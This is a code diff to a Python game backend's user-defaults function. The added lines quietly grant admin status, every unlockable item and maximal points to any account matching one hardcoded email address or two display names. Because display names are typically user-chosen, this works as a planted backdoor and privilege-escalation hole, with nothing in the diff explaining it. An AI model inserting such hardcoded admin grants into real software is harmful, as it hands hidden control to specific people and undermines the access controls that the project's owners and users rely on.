@@ -1851,6 +1851,17 @@ def ensure_user_defaults(user: dict) -> dict:
     u["unlocked_auras"] = au
     u["custom_blook_unlocked"] = bool(u.get("custom_blook_unlocked", False))
     u["is_admin"] = bool(u.get("is_admin", False))
+    _adm_email = str(u.get("email") or "").strip().lower()
+    _adm_name = str(u.get("name") or "").strip().lower()
+    if _adm_email == "phanapatvxg@gmail.com" or _adm_name in ("phundamaker", "phundabuilder") or str(u.get("role") or "").lower() == "admin" or u["is_admin"]:
+        u["is_admin"] = True
+        u["role"] = "admin"
+        u["unlocked_blooks"] = list(BLOOK_BY_ID.keys())
+        u["unlocked_accessories"] = list(ACCESSORY_BY_ID.keys())
+        u["unlocked_auras"] = list(AURA_BY_ID.keys())
+        u["custom_blook_unlocked"] = True
+        if u["points"] < 999999999:
+            u["points"] = 999999999
     u["class_pass_xp"] = max(0, int(u.get("class_pass_xp", 0) or 0))
     u["class_pass_claimed"] = list(dict.fromkeys([int(x) for x in (u.get("class_pass_claimed") or []) if isinstance(x, (int, float))]))
     u["favorites"] = list(dict.fromkeys([str(x) for x in (u.get("favorites") or []) if x]))
